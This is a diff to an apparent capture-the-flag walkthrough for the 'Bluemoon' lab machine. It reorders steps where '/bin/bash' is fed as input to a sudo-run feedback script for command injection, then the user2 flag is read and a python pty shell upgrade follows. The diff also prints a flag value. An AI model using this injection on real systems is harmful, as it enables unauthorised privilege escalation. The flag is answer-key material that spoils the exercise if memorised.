@@ -137,18 +137,18 @@ Inspecting and running the script as `jerry` allows command injection when promp
 sudo -u jerry /home/robin/project/feedback.sh
 # Enter Your Name : jerry
 # Enter You FeedBack About This Target Machine : /bin/bash
-```
-![image alt](https://github.com/sharah02/Vulnerable-Machine-Bluemoon/blob/c7fdae0898534e8a0f9231539981464a7cc1c801/Picture14.jpg)
-
-We navigate to `jerry`'s home directory to capture the second flag and upgrade our shell:
-
-```bash
 whoami
 cd /home/jerry
 cat user2.txt
-python -c 'import pty; pty.spawn("/bin/bash")'
 ```
 * **Flag 2:** `Fl4g{Y0ur34ch3du53r25uc355ful1y}`
+![image alt](https://github.com/sharah02/Vulnerable-Machine-Bluemoon/blob/c7fdae0898534e8a0f9231539981464a7cc1c801/Picture14.jpg)
+
+We upgrade our shell:
+
+```bash
+python -c 'import pty; pty.spawn("/bin/bash")'
+```
 ![image alt](https://github.com/sharah02/Vulnerable-Machine-Bluemoon/blob/c7fdae0898534e8a0f9231539981464a7cc1c801/Picture15.jpg)
 
 ### 2. Vertical Escalation (`jerry` $\rightarrow$ `root`)
